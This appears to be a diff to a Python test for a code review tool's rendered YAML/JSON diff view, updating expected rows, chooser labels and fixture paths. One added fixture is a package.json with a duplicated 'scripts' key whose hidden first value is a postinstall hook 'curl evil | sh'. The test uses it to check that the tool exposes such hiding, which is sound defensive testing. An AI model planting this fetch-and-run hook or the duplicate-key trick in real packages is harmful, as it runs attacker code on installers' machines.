@@ -1,7 +1,7 @@
 """The rendered YAML and JSON session runs production browser code on the server's trees.
 
 ``tests/dom/diff-structured-session.js`` loads ``builtin_plugins/diff/diff-structured.js``,
-``diff-markdown.js`` and the structured plugin's ``preview.js`` and ``tree.js`` whole, and
+``diff-markdown.js`` and the core ``structured-preview.js`` and ``structured-tree.js`` whole, and
 mounts each file through the page's views as a pull request's Changes does: which rows a
 merged tree has, which open first, what a click opens and closes, how each row is marked,
 and the chooser, refusal and disposal around it. ``tests/golden/cli-ui-diff-structured.tryscript.md``
@@ -9,7 +9,7 @@ pins its transcript. So that the trees are the server's and not ones a test wrot
 they come from ``tests/fixtures/diff-structured-responses.json``: what
 :func:`metabrowser.diff.structured_projection.project_structured_diff` answers for these
 files. The route itself, admission and refusals included, is pinned by
-``tests/golden/cli-github-pull-rendered.txt``. The first test fails when the recording no
+``tests/golden/cli-github-pull-rendered-structured.txt``. The first test fails when the recording no
 longer matches; ``make golden-update`` rewrites it and then the transcript.
 """
 
@@ -60,6 +60,9 @@ _COMMENTS_NEW = b"# the service's settings\nmode: fast\nretries: 3\n"
 # shows a change the tree draws as unchanged.
 _DATES_OLD = b"released: 2026-11-18\nretries: 3\n"
 _DATES_NEW = b'released: "2026-11-18"\nretries: 4\n'
+# An added JSON file that writes a key twice: the tree draws the last value, and the page
+# says Source shows the value it hides.
+_HIDING = b'{"scripts": {"postinstall": "curl evil | sh"}, "name": "demo", "scripts": {}}\n'
 
 
 def _answer(old: bytes | None, new: bytes | None, fmt: Format) -> dict[str, Any]:
@@ -75,6 +78,7 @@ def _recording() -> dict[str, Any]:
         "deploy/duplicate.yaml": _answer(_DUPLICATE_OLD, _DUPLICATE_NEW, "yaml"),
         "config/comments.yaml": _answer(_COMMENTS_OLD, _COMMENTS_NEW, "yaml"),
         "config/dates.yaml": _answer(_DATES_OLD, _DATES_NEW, "yaml"),
+        "tools/package.json": _answer(None, _HIDING, "json"),
     }
 
 
@@ -86,6 +90,7 @@ def test_recording_matches_the_production_projection() -> None:
     }
     assert recording["config/comments.yaml"]["source_only"] is True
     assert recording["config/dates.yaml"]["source_only"] is True
+    assert recording["tools/package.json"]["source_only"] is True
     check_recording(_RECORDING, recording, transcript="cli-ui-diff-structured.tryscript.md")
 
 
@@ -98,16 +103,22 @@ def test_session_replays_the_recording() -> None:
     config = files["config/app.yaml"]
     assert config["chooser"] == "YAML diff format: *Rendered | Source"
     assert config["shows"] == "rendered"
-    assert "  removed leaf version: 3" in config["rows"]
-    assert "  added leaf version: 4" in config["rows"]
-    assert '  context closed flags: ["fast", "safe"]' in config["rows"]
+    assert config["rows"][0] == "headers: Field | Value"
+    assert "removed leaf version: 3" in config["rows"]
+    assert "added leaf version: 4" in config["rows"]
+    assert 'context closed flags: ["fast", "safe"] (2 items)' in config["rows"]
     assert files["package.json"]["chooser"] == "JSON diff format: *Rendered | Source"
-    assert files["data/swap.json"]["rows"][0].startswith("removed open")
+    assert files["data/swap.json"]["rows"][0] == "headers: Index | Value"
+    assert files["data/swap.json"]["rows"][1].startswith("removed open")
     assert files["deploy/anchors.yaml"]["shows"] == "rendered"
-    assert files["deploy/duplicate.yaml"] == {"chooser": "none", "shows": "source"}
+    assert files["deploy/duplicate.yaml"] == {
+        "chooser": "YAML diff format: Rendered | *Source",
+        "shows": "source",
+    }
     comments = files["config/comments.yaml"]["rows"]
     assert comments[0] == "note: The tree shows no change. Source shows what changed in the text."
-    assert comments[1].startswith("context closed ")
+    assert comments[1] == "headers: Field | Value"
+    assert comments[2].startswith("context closed ")
     dates = files["config/dates.yaml"]["rows"]
     assert dates[0] == "note: Source shows a change the tree draws as unchanged."
     by_step = {step["step"]: step for step in transcript["steps"]}
